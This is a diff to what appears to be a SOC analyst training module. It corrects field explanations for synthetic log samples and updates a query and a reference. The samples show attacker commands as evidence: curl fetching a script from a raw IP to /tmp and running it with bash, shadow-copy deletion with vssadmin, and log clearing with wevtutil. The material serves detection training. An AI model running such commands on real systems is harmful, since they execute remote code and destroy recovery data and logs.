@@ -659,7 +659,7 @@ Mar 14 03:42:01 web-app-01 sudo:   deploy : TTY=pts/0 ; PWD=/tmp ;
       {
         label: 'auditd — process execution on Linux', source: 'Linux audit subsystem (synthetic training data)',
         kind: 'linux',
-        content: `type=EXECVE msg=audit(1710399771.204:5210): argc=4 a0="/usr/bin/curl"
+        content: `type=EXECVE msg=audit(1710399771.204:5210): argc=5 a0="/usr/bin/curl"
   a1="-s" a2="http://203.0.113.50/x.sh" a3="-o" a4="/tmp/x.sh"
 type=SYSCALL msg=audit(1710399771.204:5210): exe="/usr/bin/curl"
   uid=1002(deploy) gid=1002(deploy)
@@ -668,7 +668,7 @@ type=EXECVE msg=audit(1710399775.910:5211): argc=2
 type=SYSCALL msg=audit(1710399775.910:5211): exe="/bin/bash"
   uid=1002(deploy) gid=1002(deploy)`,
         fields: [
-          { name: 'EXECVE argc/a0..a4', meaning: 'the full command line of every execution — the Linux counterpart of CommandLine' },
+          { name: 'EXECVE argc/a0..a4', meaning: 'the full command line of every execution — the Linux counterpart of CommandLine. auditd argc must equal the number of a-arguments shown: argc=5 for a0..a4, argc=2 for a0..a1 — a mismatch means the log was truncated or hand-edited' },
           { name: 'exe=', meaning: 'the binary that executed — the actor' },
           { name: 'uid=1002(deploy)', meaning: 'the effective user — ties execution to the compromised account' },
           { name: 'curl from raw IP to /tmp', meaning: 'download-then-execute pattern: fetch script, land in world-writable path, run with bash' },
@@ -826,7 +826,8 @@ index=identity OR index=endpoint user=amara.okoye earliest=-24h
     EventCode=4625, "logon-failure",
     EventCode=4672, "special-privileges",
     EventCode=4688, "process-create", true(), "other")
-| stats count by kind, _time span=15m
+| bin _time span=15m
+| stats count by kind, _time
 | sort _time
 
 # RESULT (excerpt): 06:00-06:15: logon-failure x2, logon-success x1,
@@ -1468,7 +1469,7 @@ coverage gap now part of the escalation.`,
       'Why does upload-then-request matter more than either event alone?',
     ],
     refs: [
-      { label: 'OWASP Top 10 (2021 release) — the reference categorization of web application risks', note: 'the shared vocabulary for web findings' },
+      { label: 'OWASP Top 10 (2025 release) — the reference categorization of web application risks', note: 'the shared vocabulary for web findings' },
       { label: 'OWASP ModSecurity Core Rule Set documentation', note: 'what WAF rules actually detect, and their limits' },
     ],
     summary: {
@@ -1709,7 +1710,7 @@ NOT ESTABLISHED: lateral movement; credential theft beyond
 # (isolation beat the network spread).`,
         fields: [
           { name: 'vssadmin delete shadows', meaning: 'destroying the recovery path — the single highest-urgency command string you will ever see' },
-          { name: 'wevtutil cl', meaning: 'log clearing: anti-forensics that also PROVES intent — event 1102 fires in the Security log when it is cleared' },
+          { name: 'wevtutil cl', meaning: 'log clearing: anti-forensics that opens the question rather than closing it — event 1102 fires in the Security log when it is cleared; who cleared it, from where, and what else they touched is the investigation' },
           { name: 'taskkill backup agent', meaning: 'killing the safety net before the kill stroke — precursor, not noise' },
           { name: 'isolation at 22:41:52', meaning: 'why response speed is measured in seconds here: 21 seconds decided the share-fate of a file server' },
         ],
